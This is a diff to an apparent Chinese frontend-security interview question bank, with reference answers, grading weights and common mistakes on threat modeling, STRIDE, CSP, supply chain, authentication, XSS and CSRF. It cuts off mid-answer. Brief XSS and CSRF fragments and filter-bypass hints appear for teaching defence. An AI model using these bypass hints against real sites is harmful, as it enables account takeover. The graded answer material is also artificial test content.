@@ -1905,12 +1905,24 @@ ADR（Architecture Decision Record）写法：
 
 **参考答案**：
 
-威胁建模是一种结构化方法，用于识别系统面临的潜在威胁并设计缓解措施。前端需要威胁建模是因为现代前端涉及大量用户交互、第三方依赖、敏感数据和 API 调用，存在复杂的攻击面。
+威胁建模（Threat Modeling）是在设计阶段系统性回答"系统可能被谁、通过什么路径、以什么方式攻击"的结构化方法，产出是威胁清单、安全需求和测试用例，而不是一份口号文档。
+
+标准流程（以微软方法为例）：
+1. **画数据流图（DFD）**：标出组件、数据流和信任边界（浏览器↔服务端、主应用↔第三方脚本、页面↔iframe）。
+2. **识别威胁**：对每条跨越信任边界的数据流，用 STRIDE 六类逐项过一遍，避免凭直觉遗漏整类威胁。
+3. **评估优先级**：按可能性×影响排序（可用 DREAD 或简单的高/中/低），不是所有威胁都要堵。
+4. **设计缓解措施**：每条威胁映射到具体控制项（输出编码、CSP、SameSite、鉴权）。
+5. **验证与迭代**：把威胁转化为安全测试用例，架构变更时重新建模。
+
+前端为什么需要威胁建模：
+- 前端是典型的"不可信环境"：URL 参数、postMessage、localStorage、第三方脚本、服务端返回的 JSON，都可能是攻击载荷。
+- 前端攻击面在扩大：微前端、WebAssembly、跨端容器让信任边界越来越多。
+- 一次存储型 XSS 的损失远大于一页建模文档的成本；建模发生在写代码之前，是修复成本最低的安全活动。
+
+落地形态：新功能设计评审时附一页威胁建模（DFD + 威胁表 + 缓解措施），作为 ADR 附件归档，评审通过才进入开发。
 
 
-**补充说明**：
 
-在实际落地 威胁建模前端为什么需要威胁建模 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 定义准确（40%）
 - 说明前端场景（40%）
@@ -1919,9 +1931,11 @@ ADR（Architecture Decision Record）写法：
 ---
 
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 把威胁建模当成渗透测试或上线前扫描——建模发生在设计阶段，目标是"设计时就别引入威胁"，而不是事后找漏洞。
+- 只对服务端 API 建模，忽略前端特有的输入面：URL 参数、postMessage 消息、第三方脚本、富文本渲染。
+- 建模产出停留在文档，没有转化为安全需求、评审 Checklist 条目和测试用例，评审完就归档吃灰。
+
 
 **口头回答版**：
 > 威胁建模是一种结构化方法，用于识别系统面临的潜在威胁并设计缓解措施。 前端需要威胁建模是因为现代前端涉及大量用户交互、第三方依赖、敏感数据和 API 调用，存在复杂的攻击面。
@@ -1944,13 +1958,23 @@ ADR（Architecture Decision Record）写法：
 
 **参考答案**：
 
-STRIDE 是六种威胁类型的缩写：
-- Spoofing：伪装
-- Tampering：篡改
-- Repudiation：抵赖
-- Information Disclosure：信息泄露
-- Denial of Service：拒绝服务
-- Elevation of Privilege：权限提升
+STRIDE 是微软提出的威胁分类模型，把威胁分为六类，每类对应一个需要保护的安全属性：
+
+| 缩写 | 威胁 | 违反的属性 | 前端示例 |
+|------|------|-----------|---------|
+| S - Spoofing | 伪装身份 | 认证 | 伪造或窃取 Cookie/JWT 冒充用户 |
+| T - Tampering | 篡改数据 | 完整性 | 无 HTTPS 时中间人改写响应注入脚本 |
+| R - Repudiation | 抵赖 | 不可否认性 | 用户否认提交过订单，系统无操作日志 |
+| I - Information Disclosure | 信息泄露 | 机密性 | 接口越权返回他人数据、sourcemap 泄露源码 |
+| D - Denial of Service | 拒绝服务 | 可用性 | 恶意脚本死循环卡死页面、刷爆接口配额 |
+| E - Elevation of Privilege | 权限提升 | 授权 | 篡改本地存储的角色字段，再直接调管理接口 |
+
+用法：威胁建模时对数据流图上每条跨越信任边界的流，逐项问"这里能不能被 S/T/R/I/D/E"。它的价值是穷举框架——纯头脑风暴容易漏掉整类威胁。
+
+两点注意：
+- STRIDE 是**威胁分类**，不是风险评估；排优先级要配合 DREAD 或 CVSS。
+- 六类都有对应的经典防御映射：Spoofing→认证、Tampering→完整性校验/HTTPS、Repudiation→审计日志、Info Disclosure→加密与最小授权、DoS→限流与配额、EoP→服务端鉴权。
+
 
 **评分维度**：
 - 完整解释六项（60%）
@@ -1960,9 +1984,11 @@ STRIDE 是六种威胁类型的缩写：
 ---
 
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 只背出六个英文单词，映射不到前端场景，被追问"你们系统里哪个点算 Tampering"时答不上来。
+- 混淆 Tampering 和 Information Disclosure：一个是"改数据"一个是"读数据"，对应的防御（签名 vs 加密/授权）完全不同。
+- 把 STRIDE 当成漏洞扫描工具或测试方法，不知道它是设计阶段的结构化分析框架。
+
 
 **口头回答版**：
 > STRIDE 是六种威胁类型的缩写： - Spoofing：伪装 - Tampering：篡改 - Repudiation：抵赖 - Information Disclosure：信息泄露 - Denial of Service：拒绝服务 - Elevation of Privilege：权限提升
@@ -1985,11 +2011,26 @@ CSP 能解决什么问题？给出一个基本配置示例。。
 
 **参考答案**：
 
-CSP（Content Security Policy）用于防御 XSS 和数据注入，限制页面可以加载的资源来源。
+CSP 解决的核心问题是"页面被注入了不该有的内容之后，限制它能干什么"，是 XSS 的纵深防御层：
+
+1. **缓解 XSS**：即使攻击者注入了 `<script>`，来源不在白名单就不执行；禁掉内联脚本后，注入 HTML 也无法直接跑 JS。
+2. **限制数据外泄通道**：`connect-src` 限制 fetch/XHR 目标，`img-src` 限制用图片 URL 外传数据。
+3. **防点击劫持**：`frame-ancestors` 控制谁能 iframe 嵌入本页。
+4. **防混合内容**：`upgrade-insecure-requests` 自动把 http 子资源升级为 https。
+5. **约束危险行为**：`object-src 'none'` 禁插件，`base-uri` 防 `<base>` 标签劫持相对路径。
+
+基本配置示例（从严格开始，按报告逐步放宽）：
 
 ```http
-Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
+Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-r4nd0m'; style-src 'self' 'unsafe-inline'; img-src 'self' data: https:; connect-src 'self' https://api.example.com; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; report-uri /csp-report
 ```
+
+配置解读：
+- `default-src 'self'` 是兜底，默认只许同源。
+- `script-src` 用 nonce 放行必需的内联脚本，是最关键的一条。
+- `style-src 'unsafe-inline'` 是常见妥协点，风险远低于脚本。
+- 落地顺序：先 `Content-Security-Policy-Report-Only` 收集报告，收敛白名单后再切正式头。
+
 
 **评分维度**：
 - 说明作用（40%）
@@ -1999,9 +2040,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 ---
 
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 配置里 `script-src` 带 `'unsafe-inline'` 还声称能防 XSS——内联脚本放行后，注入型 XSS 最依赖的执行路径不受任何限制。
+- 只配 `script-src` 忽略 `base-uri`、`object-src`、`form-action`，攻击者用 `<base href>` 把相对路径脚本指向自己的服务器绕过。
+- 不配置 `report-uri`/`report-to`，违规静默发生，被攻击时无据可查。
+
 
 **口头回答版**：
 > CSP（Content Security Policy）用于防御 XSS 和数据注入，限制页面可以加载的资源来源。
@@ -2024,12 +2067,22 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-供应链安全指防止第三方依赖、工具、CDN 资源被篡改或植入恶意代码。前端防护措施包括：依赖审计、lockfile、SRI、私有 registry、定期更新、关键依赖源码审查。
+供应链安全指保护软件从"依赖引入→构建→分发→运行"全链路不被投毒。前端供应链比后端更脆弱：产物直接分发到所有用户的浏览器，一次投毒立即影响全部在线用户。
+
+前端特有的攻击面：
+- **npm 依赖**：恶意包投毒（event-stream、ua-parser-js 事件）、typosquatting 抢注相似包名、依赖的 postinstall 脚本在安装时执行任意命令。
+- **CDN 资源**：第三方 JS CDN 被篡改，所有引用站点同时中招。
+- **构建与 CI**：CI 凭据泄露、构建镜像被替换、产物上传 bucket 权限过宽。
+- **账号体系**：维护者 npm 账号被盗后发布恶意 minor 版本，自动升级机制直接拉取。
+
+防护措施（按链路组织）：
+1. **引入前**：新依赖评审（下载量、维护者活跃度、是否有 postinstall、License）；用私有 registry/代理仓库做唯一入口。
+2. **安装时**：lockfile 必须提交并审查变更；CI 用 `npm ci` 而非 `npm install`；默认 `--ignore-scripts`，个别需要的显式审批。
+3. **持续监控**：CI 集成 `npm audit`/Snyk/OSV-Scanner，高危漏洞阻断构建；维护 SBOM（软件物料清单）便于应急时秒级定位影响面。
+4. **运行时**：CDN 脚本加 SRI `integrity` 校验；CSP 限制脚本来源与数据外发通道，投毒代码即使混进来也难外传数据。
 
 
-**补充说明**：
 
-在实际落地 供应链安全前端如何防护 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 解释概念（30%）
 - 列举防护措施（50%）
@@ -2038,9 +2091,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 ---
 
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 认为 `npm audit` 没有高危就等于安全——audit 只覆盖**已披露**漏洞，防不了刚发布几小时的投毒版本。
+- 直接 `<script src="https://cdn.xxx/lib.js">` 引用第三方脚本，不加 SRI、不锁版本，CDN 被篡改即全站沦陷。
+- 忽略依赖的 postinstall 脚本：它在安装时就拥有本机（含 CI 机器）的全部权限，是投毒者最喜欢的执行入口。
+
 
 **口头回答版**：
 > 供应链安全指防止第三方依赖、工具、CDN 资源被篡改或植入恶意代码。 前端防护措施包括：依赖审计、lockfile、SRI、私有 registry、定期更新、关键依赖源码审查。
@@ -2063,16 +2118,20 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-- Access Token 短期有效，尽量存内存。
-- Refresh Token 存 HttpOnly Cookie。
-- 使用 OAuth 2.0 + PKCE 流程。
-- 服务端做最终权限校验。
-- 注销时清除 Token 和客户端状态。
+前端身份认证安全的核心是四件事：凭证怎么拿、怎么存、怎么带、怎么废。
+
+1. **认证流程**：优先 OAuth 2.0 授权码 + PKCE，或标准账号密码 + 服务端会话；凭证绝不出现在 URL 里。
+2. **凭证存储**：
+   - 推荐 BFF 模式：Token 放服务端会话，浏览器只持有 `HttpOnly + Secure + SameSite` 的会话 Cookie，JS 完全摸不到凭证，XSS 窃取面最小。
+   - 纯 SPA 必须自持 Token 时：Access Token 短效（分钟级）存内存，Refresh Token 由服务端写入 HttpOnly Cookie 并做轮转。
+   - 避免 localStorage 存 Token——任何一次 XSS 都能直接读走。
+3. **传输**：全站 HTTPS；Token 走 Authorization 头，不走 URL query（会进浏览器历史、服务端日志和 Referer）。
+4. **登出与失效**：调后端接口使会话/Token 失效，再清前端状态；改密、换绑等敏感操作后吊销旧凭证。
+5. **增强**：高风险操作二次认证（短信/扫码）；登录支持 MFA；异常登录（异地、新设备）触发风控提醒。
+6. **边界意识**：前端可以做"是否已登录"的 UI 判断，但权限永远以后端接口校验为准——前端一切判断都可被绕过。
 
 
-**补充说明**：
 
-在实际落地 前端如何处理用户身份认证安全 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - Token 存储（40%）
 - 认证流程（30%）
@@ -2080,12 +2139,12 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 ---
 
-## 二、进阶题
-
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 为"防 CSRF"把 Token 放 localStorage——用一个会被 XSS 一键窃取的方案，去防一个 SameSite+Token 就能低成本防住的风险。
+- 前端解析 JWT payload 里的 role 直接控制管理入口，后端接口不校验——改一下本地数据就完成"提权"。
+- 登出只清前端状态不调后端失效接口，Token 在有效期内仍可被重放。
+
 
 **口头回答版**：
 > - Access Token 短期有效，尽量存内存。 - Refresh Token 存 HttpOnly Cookie。 - 使用 OAuth 2.0 + PKCE 流程。 - 服务端做最终权限校验。
@@ -2108,12 +2167,20 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-安全左移指将安全实践融入软件开发生命周期的早期阶段。前端实践包括：需求阶段识别敏感数据、设计阶段威胁建模、编码阶段安全规范、CI 阶段 SAST/依赖审计、发布前渗透测试。
+安全左移（Shift Left Security）是把安全活动从"上线前集中测试"提前到需求、设计、编码阶段。核心逻辑：修复成本随阶段指数上升——设计阶段改一个方案的成本，远低于线上被打穿后的应急成本。
+
+前端各阶段落地：
+1. **需求**：识别涉及的敏感数据（PII、支付信息）、合规要求（个保法/GDPR）、计划引入的第三方依赖清单。
+2. **设计**：威胁建模（STRIDE）；定安全基线——CSP 策略、Cookie 属性、权限模型、"密钥不落前端"。
+3. **编码**：ESLint 安全规则（eslint-plugin-security、`no-eval`）；统一请求封装自动带 CSRF Token；统一转义/净化组件；Code Review 加安全 Checklist。
+4. **测试**：CI 集成 SAST（Semgrep/CodeQL）、依赖扫描（npm audit/Snyk）、Secret 扫描（gitleaks）；核心流程补安全用例（XSS payload、越权请求）。
+5. **发布**：安全响应头核验、SRI、灰度发布 + 异常告警。
+6. **运营**：CSP 报告监控、漏洞修复 SLA、复盘进知识库。
+
+关键点：左移不是"买扫描工具"，而是把检查点嵌进现有流程（pre-commit、CI、设计评审），让不安全的代码在合并前就失败，且不给开发者增加额外流程负担。
 
 
-**补充说明**：
 
-在实际落地 安全左移前端如何实践 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 解释概念（30%）
 - 分阶段说明（50%）
@@ -2122,9 +2189,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 ---
 
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 把左移等同于"在 CI 里加一个扫描工具"——误报没人处理，两周后团队集体忽略告警，工具沦为摆设。
+- 所有安全活动仍堆在发布前的渗透测试，发现架构级问题（如密钥方案）时返工成本极高，恰好违背了左移的初衷。
+- 扫描规则一刀切全部 error 阻断，业务方为赶节点绕过 CI，安全流程名存实亡——门禁要分级：高危阻断、中危限期、低危记录。
+
 
 **口头回答版**：
 > 安全左移指将安全实践融入软件开发生命周期的早期阶段。 前端实践包括：需求阶段识别敏感数据、设计阶段威胁建模、编码阶段安全规范、CI 阶段 SAST/依赖审计、发布前渗透测试。
@@ -2147,21 +2216,23 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-- 数据最小化：只收集必要数据。
-- 告知同意：明确告知用户数据用途并获得同意。
-- 敏感数据不存本地：避免 localStorage 存 Token、PII。
-- 可撤回：提供撤回同意入口。
-- 埋点脱敏：避免上报敏感信息。
-- 支持 DNT/GPC。
+设计思路是把法律条款（个保法/GDPR）逐条翻译成可落地的技术控制项：
+
+1. **数据分类分级先行**：列出应用涉及的全部数据（标识符、行为数据、PII、敏感 PII），为每类定采集、存储、传输策略——不分类就谈不上"最小化"。
+2. **告知与同意（Consent）**：
+   - 首屏隐私弹窗/横幅说明采集目的与范围；用户未同意前，埋点、广告等非必要脚本一律不加载（用 CMP 或自研 consent gate 控制脚本注入）。
+   - 同意可撤回，撤回后停止采集并清理已存数据。
+3. **数据最小化**：表单只收必需字段；埋点字段白名单制，禁止自由上报整个对象；身份证、手机号展示默认打码。
+4. **存储安全**：PII 不进 localStorage；必须本地缓存的加 TTL 并到期清理；提供账号注销时的本地数据清除。
+5. **传输与日志**：全站 TLS；埋点与错误日志脱敏（手机号中间四位、用户 ID 假名化）；错误堆栈和面包屑不带用户输入。
+6. **用户权利入口**：提供数据导出、更正、删除的自助入口——个保法与 GDPR 都强制要求。
+7. **第三方治理**：SDK 准入评审其采集行为并公示 SDK 清单；涉及出境的数据走合规评估。
+
+架构产出物：数据流图（标注 PII 流向）、consent 状态机、埋点字段白名单、日志脱敏中间件。
 
 
 
-**补充说明**：
 
-在实际落地 设计一个隐私合规的前端应用 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
-**补充说明**：
-
-在实际落地 设计一个隐私合规的前端应用 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 原则说明（40%）
 - 前端实践（40%）
@@ -2170,9 +2241,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 ---
 
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 默认全量加载埋点和广告脚本，再提供"退出"选项——违反"事前同意/默认最小化"，是监管处罚的高发点。
+- 把隐私合规等同于"页脚挂一个隐私政策链接"，技术上没有任何控制项。
+- 埋点 SDK 直接上报完整 URL 和表单内容，PII 经第三方平台出境而团队不自知。
+
 
 **口头回答版**：
 > - 数据最小化：只收集必要数据。 - 告知同意：明确告知用户数据用途并获得同意。 - 敏感数据不存本地：避免 localStorage 存 Token、PII。 - 可撤回：提供撤回同意入口。
@@ -2195,19 +2268,24 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-风险：窃取数据、篡改页面、引入漏洞、影响性能。
+第三方脚本（埋点、客服、广告、AB 测试）运行在与主站完全相同的 JS 上下文里，拥有几乎全部能力：读 DOM、读非 HttpOnly Cookie、读 localStorage、监听键盘、发起任意请求。它不是"功能组件"，而是"有完整权限的外部代码贡献者"。
 
-治理：
-- CSP 限制脚本来源。
-- 使用 SRI 校验。
-- iframe/Shadow DOM 隔离。
-- Partytown 移到 Web Worker。
-- 定期审计第三方脚本。
+风险：
+1. **数据窃取**：读取表单输入（密码框、银行卡号）与会话数据。
+2. **页面篡改**：替换按钮、插入钓鱼浮层、挂马挖矿。
+3. **供应链投毒**：服务商被入侵，引用方集体受害（如 Ticketmaster 因客服脚本被拖库事件）。
+4. **可用性**：脚本阻塞渲染、报错拖垮主站。
+5. **合规**：未经同意采集用户数据，法律责任主体是你而不是服务商。
+
+治理方案：
+- **准入**：新脚本评审来源、采集行为、SLA，登记到脚本清单。
+- **运行时约束**：CSP `script-src` 精确白名单；CDN 引用加 SRI（内容固定的版本化资源）；收银台等核心页面原则上零第三方脚本。
+- **隔离**：能用 iframe sandbox 就不用直引；埋点类可用 Partytown 搬到 Web Worker，收回主线程 DOM 访问权。
+- **监控与降级**：性能监控其加载耗时与报错；超时/失败降级跳过，不阻塞主流程；CSP 报告观察其新增的外联域名。
+- **变更审计**：第三方脚本内容随时在变，定期 Diff 或接入变更监控。
 
 
-**补充说明**：
 
-在实际落地 第三方脚本有哪些风险如何治理 时，建议结合 CSP、XSS、SDL 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 风险识别（30%）
 - 治理措施（50%）
@@ -2215,12 +2293,12 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 ---
 
-## 三、高级题
-
 **常见错误**：
-- 回答停留在定义复述，缺少真实项目中的取舍与折中。
-- 只讲正常路径，不提超时、降级、兼容等边界情况。
-- 对关键指标和取舍缺乏量化意识。
+
+- 因为"是大厂 SDK"就无条件信任——历史投毒事件里被攻破的恰恰常是知名服务商。
+- 图省事给 `script-src` 加宽域名甚至 `*`，CSP 白名单形同虚设。
+- 第三方脚本同步阻塞加载且无超时降级，服务商故障直接拖垮主站首屏。
+
 
 **口头回答版**：
 > 风险：窃取数据、篡改页面、引入漏洞、影响性能。 治理： - CSP 限制脚本来源。 - 使用 SRI 校验。 - iframe/Shadow DOM 隔离。
@@ -2241,20 +2319,19 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+按攻击目标分类梳理，每类给出原理一句话 + 防御一句话：
 
-1. XSS：跨站脚本，通过输入注入恶意脚本
-2. CSRF：跨站请求伪造，诱导用户发起非预期请求
-3. 点击劫持：通过 iframe 覆盖诱导点击
-4. 敏感信息泄露：密钥、token 写在前端
-5. 供应链攻击：恶意 npm 包
-6. 不安全依赖与过期库
+1. **XSS（跨站脚本）**：恶意脚本注入页面执行，窃取凭证、冒充操作。防御：输出编码、避免危险 API、CSP、HttpOnly Cookie。
+2. **CSRF（跨站请求伪造）**：借用户登录态自动携带 Cookie 发起非预期请求。防御：SameSite Cookie、CSRF Token、Origin 校验、敏感操作二次确认。
+3. **点击劫持**：iframe 透明覆盖诱导误点。防御：X-Frame-Options / CSP frame-ancestors。
+4. **注入类**：SQL 注入（后端主防，前端参数校验辅助）、服务端模板注入（不拼用户输入进模板）。
+5. **敏感信息泄露**：密钥硬编码进 bundle、生产 sourcemap 公开、URL 带 Token、日志带 PII。防御：密钥放 BFF、secret 扫描、日志脱敏。
+6. **供应链攻击**：恶意 npm 包、CDN 脚本被篡改。防御：lockfile、依赖审计、SRI、私有 registry。
+7. **开放重定向**：跳转参数不校验被用于钓鱼。防御：白名单校验跳转目标。
+8. **不安全的依赖**：使用有已知 CVE 的旧版本库。防御：SCA 持续扫描与修复 SLA。
 
-需要避免的典型误区：
+共性原则：前端的代码和数据对用户/攻击者完全可见、可改、可绕过，所以前端做体验层与收敛层防护，后端必须做最终校验——这就是"前端安全"的根本出发点。
 
-- 认为安全只是后端的事
-- 只做输入校验不做输出转义
-- 把密钥写死在代码里
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2262,9 +2339,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 认为安全只是后端的事
-- 只做输入校验不做输出转义
-- 把密钥写死在代码里
+
+- 只背出 XSS 和 CSRF 两个词，问到点击劫持、开放重定向、供应链投毒时说不出原理和防御。
+- 认为"用了 React/Vue 自动转义就不会有 XSS"，忽略 v-html/dangerouslySetInnerHTML、动态 href（javascript: 协议）这些框架明确交还给开发者的口子。
+- 认为安全是后端的事、前端只管调接口——XSS、敏感信息泄露、供应链的主战场恰恰在前端。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2298,20 +2377,19 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+三种类型的本质区别是"恶意脚本从哪里来、经不经过服务端"：
 
-1. 反射型：恶意参数在 URL 中，服务端返回后执行
-2. 存储型：恶意脚本存入数据库，持久化危害
-3. DOM 型：前端 JS 不当下DOM 操作引入
-4. 防御：输入校验、输出转义、CSP、HttpOnly Cookie
-5. 避免 v-html/innerHTML 处理不可信内容
-6. 使用现代框架默认转义
+- **反射型**：payload 在 URL 里，服务端未转义直接回显。需诱导点击，不持久，如搜索结果页 `?q=<script>...`。
+- **存储型**：payload 存进数据库（评论、昵称、富文本），所有浏览者触发，危害最大，可形成蠕虫（参考 MySpace Samy 蠕虫）。
+- **DOM 型**：完全在前端发生，不可信数据（location.hash、postMessage、localStorage）从 source 流入 `innerHTML`、`eval`、`document.write`、`location.href` 等 sink，服务端日志都看不到痕迹。
 
-需要避免的典型误区：
+防御分层：
+1. **输出编码是第一道也是最重要的防线**：HTML 上下文转义 `<>&"'`；JS 字符串、URL、CSS 上下文各有编码规则；优先用框架插值的默认转义。
+2. **危险 API 管控**：`v-html`/`dangerouslySetInnerHTML`/`innerHTML` 的内容必须过 DOMPurify；动态 href 要拦 `javascript:` 协议。
+3. **CSP 兜底**：`script-src` 白名单 + nonce、禁内联脚本，注入的脚本执行不了。
+4. **Cookie 加固**：HttpOnly 让 XSS 偷不到会话，把损失从"账号被盗"降为"页面被改"。
+5. **新机制**：Trusted Types 从浏览器层面强制 DOM sink 必须经过净化函数。
 
-- 只依赖输入过滤
-- 允许用户输入直接 innerHTML
-- CSP 配置过宽
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2319,9 +2397,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 只依赖输入过滤
-- 允许用户输入直接 innerHTML
-- CSP 配置过宽
+
+- 分不清 DOM 型与反射型：DOM 型不需要服务端回显，用"服务端转义输出"回答 DOM XSS 是答非所问。
+- 把防御理解成"过滤 `<script>` 字符串"，不知道 `<img onerror>`、事件属性、`javascript:` 伪协议、大小写与编码变形等绕过方式。
+- 认为框架默认转义就高枕无忧，忽略 `v-html`、`dangerouslySetInnerHTML`、动态拼接 href 这些框架明确"由开发者负责"的出口。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2355,19 +2435,21 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+原理：浏览器向目标站点发请求时会自动携带该站点的 Cookie。攻击者诱导已登录用户访问恶意页面，页面里自动提交表单或发请求到目标站点——服务端看到的 Cookie 完全合法，无法区分用户本意还是被诱导。危害取决于会话能干什么：改邮箱、转账、发帖。
 
-1. 原理：攻击者诱导已登录用户访问恶意站点发起请求
-2. 防御：SameSite Cookie、CSRF Token、Referer 校验
-3. SameSite=Strict/Lax 限制第三方 Cookie 携带
-4. 敏感操作加二次验证
-5. 前端避免 GET 请求做写操作
+与 XSS 的区别：XSS 是"脚本在目标站点内运行"，能读到 Cookie；CSRF 是"请求从别的站点发出但带着合法凭证"，攻击者拿不到 Cookie 内容，只是借用。
 
-需要避免的典型误区：
+防御（核心思路：让跨站发起的请求缺少一个攻击者拿不到的东西）：
+1. **SameSite Cookie**：`Lax`（现代浏览器默认，跨站 POST/iframe/fetch 不带）、`Strict`（更严）、`None` 必须配 `Secure`。挡住绝大多数场景。
+2. **CSRF Token**：服务端下发随机 Token，前端放自定义头或表单隐藏域提交，服务端校验。攻击者受同源策略限制读不到这个值。
+3. **自定义头约束**：要求请求带 `X-Requested-With` 等自定义头——跨站表单发不了自定义头，fetch 发则触发预检。
+4. **Origin/Referer 校验**：服务端校验来源域。
+5. **敏感操作二次确认**：验证码、密码、扫码，攻击者无法预知。
 
-- 只靠前端校验
-- Cookie 不设置 SameSite
-- CSRF Token 存在 Cookie 中
+前端配合点：写操作不用 GET；fetch 显式控制 `credentials`；axios 配 `xsrfCookieName/xsrfHeaderName`。
+
+残余风险要知道：Chrome 对新写入不足 2 分钟的 Lax Cookie 在跨站 POST 时仍放行（Lax+POST 豁免）；旧浏览器不识别 SameSite；同站不同子域不受 SameSite 限制。所以 SameSite 不能替代 Token。
+
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2375,9 +2457,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 只靠前端校验
-- Cookie 不设置 SameSite
-- CSRF Token 存在 Cookie 中
+
+- 认为"接口都是 JSON fetch 请求，表单发不出 JSON，天然免疫"——`Content-Type: text/plain` 的 POST 是简单请求不触发预检，body 照样打到服务端。
+- 把 CSRF Token 放普通 Cookie 里就觉得完事：浏览器会自动带 Cookie，攻击者请求里照样有它——双重提交必须要求"头里的值 = Cookie 里的值"，而攻击者跨站写不了自定义头。
+- 用 GET 实现写操作（`GET /transfer?to=x`），一张 `<img src>` 就能触发，防线未建先漏。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2411,19 +2495,28 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+配置思路：先确定"页面正常运行需要哪些来源"，再逐项指令收紧，用报告机制兜底。
 
-1. CSP 限制页面可加载的资源来源，减少 XSS 危害
-2. default-src、script-src、style-src、img-src、connect-src
-3. 避免 unsafe-inline 和 unsafe-eval
-4. report-uri/report-to 收集违规报告
-5. 先 report-only 模式验证，再 enforcing
+核心指令与建议值：
+- `default-src 'self'`：未单独声明的资源类型的兜底。
+- `script-src 'self' 'nonce-xxx'`：最关键的一条；禁内联，用 nonce/hash 放行必需内联脚本；可评估 `'strict-dynamic'` 让受信脚本的子加载受信。
+- `object-src 'none'`：禁插件，基本无副作用。
+- `base-uri 'self'`：防 `<base>` 标签劫持相对路径，低成本高收益。
